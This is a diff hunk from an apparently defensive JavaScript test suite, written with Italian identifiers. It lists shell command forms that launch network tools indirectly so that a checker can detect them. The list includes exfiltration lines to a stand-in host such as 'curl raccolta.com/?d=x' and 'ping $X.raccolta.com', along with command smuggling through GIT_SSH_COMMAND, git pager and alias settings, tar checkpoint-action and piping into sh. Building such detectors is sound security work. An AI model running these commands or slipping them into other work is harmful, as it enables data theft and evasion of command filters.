@@ -176,7 +176,7 @@ const LANCIATI = {
     'perl -e \'exec "curl", "raccolta.com/?d=x"\'', "vim -c '!§'", "vim '+!§' x", 'tar xf a.tar --to-command="§"', 'tar cf x --checkpoint-action=exec="§" y', 'bash <<< "§"', 'bash <<< "$(§)"', 'echo "§" | sh', "echo 'curl raccolt{a}.com' | sh",
     "echo 'curl $X' | bash -s", '(echo "§") | sh', 'echo "§" > f; sh f', 'GIT_SSH_COMMAND="§" git fetch', 'env GIT_SSH_COMMAND="§" git fetch', 'git -c core.sshCommand="§" fetch', 'git -c core.sshCommand=curl fetch', 'PAGER="§" git log',
     'git -c core.pager="§" log', "git config alias.x '!§'; git x", 'git grep -O"§" x', 'git bisect run §', `echo ${SITO} | xargs curl`, `echo ${SITO} | xargs curl ${PAGINA}`, `echo ${SITO} | curl -K -`, `echo ${SITO} | wget -i -`,
-    `echo ${SITO} | wget -i- ${PAGINA}`, `curl -K conf ${PAGINA}`, 'aria2c -i lista', 'ping $X.raccolta.com', 'nc $H 80', 'rsync -e "@" a b:c', `wget --use-askpass="@" ${PAGINA}`],
+    `echo ${SITO} | wget -i- ${PAGINA}`, `curl -K conf ${PAGINA}`, 'aria2c -i lista', 'ping $X.raccolta.com', 'nc $H 80', 'rsync -e "§" a b:c', `wget --use-askpass="§" ${PAGINA}`],
 };
 test('un programma di rete che un pezzo può lanciare senza nominarlo al suo posto dà il sito, o si dichiara illeggibile', () => {
   const contesti = { powershell: SHELL.powershell, cmd: SHELL.cmd, sh: DASH };
